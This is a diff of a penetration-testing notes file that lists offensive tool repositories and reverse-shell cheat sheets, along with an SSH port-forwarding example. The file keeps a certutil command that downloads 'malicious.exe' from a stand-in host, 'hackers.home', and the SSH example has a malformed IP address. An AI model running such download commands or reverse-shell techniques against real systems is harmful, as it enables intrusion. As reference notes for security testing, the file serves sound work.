@@ -17,7 +17,7 @@ https://github.com/samratashok/nishang/
 https://github.com/mzet-/linux-exploit-suggester
 
 # Reverse shell
-[Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+[PenTestMonkey Reverse Shell](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
 https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md#powershell
 https://revshells.com
 
@@ -52,10 +52,7 @@ enter
 ## SSH tunnel
 ssh -L local_port:target_ip:target_port id@ip
 
-ssh -L 9000:10.10.10.1:80  root@10.10.10.10.10
+      ssh -L 9000:10.10.10.1:80  root@10.10.10.10.10
 
 # certutil
-certutil.exe -urlcache -split -f "https://hackers.home/malicious.exe" bad.exe
-
-
-
+      certutil.exe -urlcache -split -f "https://hackers.home/malicious.exe" bad.exe
